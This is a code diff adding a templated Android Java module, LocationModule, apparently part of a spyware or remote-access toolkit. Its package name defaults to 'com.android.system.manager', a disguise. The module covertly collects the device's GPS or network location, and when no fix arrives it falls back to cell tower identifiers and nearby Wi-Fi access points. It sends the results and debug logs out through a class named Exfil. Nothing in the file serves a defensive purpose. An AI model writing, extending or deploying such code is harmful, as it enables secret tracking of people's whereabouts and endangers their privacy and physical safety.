@@ -1,0 +1,221 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.*;
+import android.content.pm.PackageManager;
+import android.location.*;
+import android.net.wifi.*;
+import android.os.*;
+import android.telephony.*;
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+import java.util.*;
+import java.util.concurrent.*;
+
+public class LocationModule {
+    public static void get(Context ctx) {
+        StringBuilder dbg = new StringBuilder("=== LOCATION DEBUG ===\n");
+        try {
+            boolean fineGranted = ctx.checkSelfPermission("android.permission.ACCESS_FINE_LOCATION") == PackageManager.PERMISSION_GRANTED;
+            boolean coarseGranted = ctx.checkSelfPermission("android.permission.ACCESS_COARSE_LOCATION") == PackageManager.PERMISSION_GRANTED;
+            dbg.append("FINE_LOCATION granted: ").append(fineGranted).append("\n");
+            dbg.append("COARSE_LOCATION granted: ").append(coarseGranted).append("\n");
+
+            if (!fineGranted && !coarseGranted) {
+                dbg.append("NO location permission!\n");
+                Exfil.send("DEBUG", dbg.toString());
+                return;
+            }
+
+            LocationManager lm = (LocationManager) ctx.getSystemService(Context.LOCATION_SERVICE);
+            if (lm == null) { dbg.append("LocationManager is null\n"); Exfil.send("DEBUG", dbg.toString()); return; }
+
+            List<String> allProviders = lm.getAllProviders();
+            dbg.append("all providers: ").append(allProviders).append("\n");
+
+            Location loc = null;
+
+            String[] tryProviders = {"gps", "network", "fused", "passive"};
+            for (String p : tryProviders) {
+                try {
+                    boolean enabled = lm.isProviderEnabled(p);
+                    dbg.append("  ").append(p).append(" enabled=").append(enabled);
+                    if (!enabled) { dbg.append("\n"); continue; }
+                    Location l = lm.getLastKnownLocation(p);
+                    if (l != null) {
+                        dbg.append(" lastKnown=").append(l.getLatitude()).append(",").append(l.getLongitude())
+                           .append(" age=").append((System.currentTimeMillis() - l.getTime()) / 1000).append("s");
+                        if (loc == null || l.getAccuracy() < loc.getAccuracy()) loc = l;
+                    } else {
+                        dbg.append(" lastKnown=null");
+                    }
+                    dbg.append("\n");
+                } catch (SecurityException se) {
+                    dbg.append("  ").append(p).append(" SecurityException: ").append(se.getMessage()).append("\n");
+                } catch (Exception e) {
+                    dbg.append("  ").append(p).append(" error: ").append(e.getMessage()).append("\n");
+                }
+            }
+
+            if (loc == null) {
+                dbg.append("no lastKnown, requesting live fix...\n");
+                CountDownLatch latch = new CountDownLatch(1);
+                final Location[] result = {null};
+
+                HandlerThread ht = new HandlerThread("loc");
+                ht.start();
+                Looper looper = ht.getLooper();
+
+                LocationListener listener = new LocationListener() {
+                    @Override public void onLocationChanged(Location l) {
+                        dbg.append("  onLocationChanged: ").append(l.getProvider())
+                           .append(" ").append(l.getLatitude()).append(",").append(l.getLongitude())
+                           .append(" acc=").append(l.getAccuracy()).append("\n");
+                        if (result[0] == null || l.getAccuracy() < result[0].getAccuracy()) {
+                            result[0] = l;
+                        }
+                        latch.countDown();
+                    }
+                    @Override public void onStatusChanged(String provider, int status, Bundle extras) {}
+                    @Override public void onProviderEnabled(String provider) {}
+                    @Override public void onProviderDisabled(String provider) {}
+                };
+
+                for (String p : tryProviders) {
+                    try {
+                        if (!lm.isProviderEnabled(p)) continue;
+                        lm.requestSingleUpdate(p, listener, looper);
+                        dbg.append("  requested update from ").append(p).append("\n");
+                    } catch (SecurityException se) {
+                        dbg.append("  request ").append(p).append(" denied: ").append(se.getMessage()).append("\n");
+                    } catch (Exception e) {
+                        dbg.append("  request ").append(p).append(" error: ").append(e.getMessage()).append("\n");
+                    }
+                }
+
+                boolean got = latch.await(30, TimeUnit.SECONDS);
+                dbg.append("latch result: ").append(got).append("\n");
+                lm.removeUpdates(listener);
+                ht.quitSafely();
+                loc = result[0];
+            }
+
+            if (loc != null) {
+                String text = "lat=" + loc.getLatitude() +
+                             " lon=" + loc.getLongitude() +
+                             " acc=" + loc.getAccuracy() + "m" +
+                             " alt=" + loc.getAltitude() +
+                             " provider=" + loc.getProvider() +
+                             " age=" + ((System.currentTimeMillis() - loc.getTime()) / 1000) + "s";
+                dbg.append("SUCCESS: ").append(text).append("\n");
+                Exfil.send("LOCATION", text);
+            } else {
+                dbg.append("FAIL: no location fix after 30s\n");
+                dbg.append("falling back to cell/wifi info...\n");
+                String cellInfo = getCellInfo(ctx, dbg);
+                String wifiInfo = getWifiInfo(ctx, dbg);
+                StringBuilder fallback = new StringBuilder();
+                fallback.append("APPROXIMATE (no GPS fix)\n");
+                if (cellInfo != null) fallback.append(cellInfo).append("\n");
+                if (wifiInfo != null) fallback.append(wifiInfo).append("\n");
+                if (cellInfo != null || wifiInfo != null) {
+                    Exfil.send("LOCATION", fallback.toString());
+                }
+            }
+        } catch (Exception e) {
+            dbg.append("EXCEPTION: ").append(e.getClass().getSimpleName()).append(" ").append(e.getMessage()).append("\n");
+        }
+        Exfil.send("DEBUG", dbg.toString());
+    }
+
+    private static String getCellInfo(Context ctx, StringBuilder dbg) {
+        try {
+            TelephonyManager tm = (TelephonyManager) ctx.getSystemService(Context.TELEPHONY_SERVICE);
+            if (tm == null) { dbg.append("  TelephonyManager null\n"); return null; }
+
+            StringBuilder sb = new StringBuilder("CELL: ");
+            sb.append("operator=").append(tm.getNetworkOperatorName());
+            sb.append(" mccmnc=").append(tm.getNetworkOperator());
+            sb.append(" type=").append(tm.getNetworkType());
+
+            try {
+                List<CellInfo> cells = tm.getAllCellInfo();
+                if (cells != null && !cells.isEmpty()) {
+                    dbg.append("  cells: ").append(cells.size()).append("\n");
+                    int count = 0;
+                    for (CellInfo ci : cells) {
+                        if (count >= 5) break;
+                        if (ci instanceof CellInfoLte) {
+                            CellIdentityLte id = ((CellInfoLte) ci).getCellIdentity();
+                            sb.append("\n  LTE cid=").append(id.getCi())
+                              .append(" tac=").append(id.getTac())
+                              .append(" mcc=").append(id.getMccString() != null ? id.getMccString() : "?")
+                              .append(" mnc=").append(id.getMncString() != null ? id.getMncString() : "?")
+                              .append(" pci=").append(id.getPci());
+                            CellSignalStrengthLte sig = ((CellInfoLte) ci).getCellSignalStrength();
+                            sb.append(" rsrp=").append(sig.getRsrp()).append("dBm");
+                        } else if (ci instanceof CellInfoGsm) {
+                            CellIdentityGsm id = ((CellInfoGsm) ci).getCellIdentity();
+                            sb.append("\n  GSM cid=").append(id.getCid())
+                              .append(" lac=").append(id.getLac())
+                              .append(" mcc=").append(id.getMccString() != null ? id.getMccString() : "?")
+                              .append(" mnc=").append(id.getMncString() != null ? id.getMncString() : "?");
+                        } else if (ci instanceof CellInfoWcdma) {
+                            CellIdentityWcdma id = ((CellInfoWcdma) ci).getCellIdentity();
+                            sb.append("\n  WCDMA cid=").append(id.getCid())
+                              .append(" lac=").append(id.getLac())
+                              .append(" mcc=").append(id.getMccString() != null ? id.getMccString() : "?")
+                              .append(" mnc=").append(id.getMncString() != null ? id.getMncString() : "?");
+                        }
+                        count++;
+                    }
+                } else {
+                    dbg.append("  cells: null or empty\n");
+                }
+            } catch (SecurityException se) {
+                dbg.append("  getAllCellInfo denied: ").append(se.getMessage()).append("\n");
+            }
+
+            dbg.append("  cell info collected\n");
+            return sb.toString();
+        } catch (Exception e) {
+            dbg.append("  cell err: ").append(e.getMessage()).append("\n");
+            return null;
+        }
+    }
+
+    private static String getWifiInfo(Context ctx, StringBuilder dbg) {
+        try {
+            WifiManager wm = (WifiManager) ctx.getApplicationContext().getSystemService(Context.WIFI_SERVICE);
+            if (wm == null) { dbg.append("  WifiManager null\n"); return null; }
+
+            StringBuilder sb = new StringBuilder("WIFI: ");
+            WifiInfo wi = wm.getConnectionInfo();
+            if (wi != null) {
+                sb.append("ssid=").append(wi.getSSID())
+                  .append(" bssid=").append(wi.getBSSID())
+                  .append(" rssi=").append(wi.getRssi()).append("dBm");
+            }
+
+            try {
+                List<ScanResult> scans = wm.getScanResults();
+                if (scans != null && !scans.isEmpty()) {
+                    sb.append("\n  nearby APs: ").append(scans.size());
+                    int count = 0;
+                    for (ScanResult sr : scans) {
+                        if (count >= 10) break;
+                        sb.append("\n  ").append(sr.BSSID).append(" ").append(sr.SSID)
+                          .append(" ch=").append(sr.frequency).append(" rssi=").append(sr.level);
+                        count++;
+                    }
+                }
+            } catch (Exception e) {
+                dbg.append("  scan err: ").append(e.getMessage()).append("\n");
+            }
+
+            dbg.append("  wifi info collected\n");
+            return sb.toString();
+        } catch (Exception e) {
+            dbg.append("  wifi err: ").append(e.getMessage()).append("\n");
+            return null;
+        }
+    }
+}
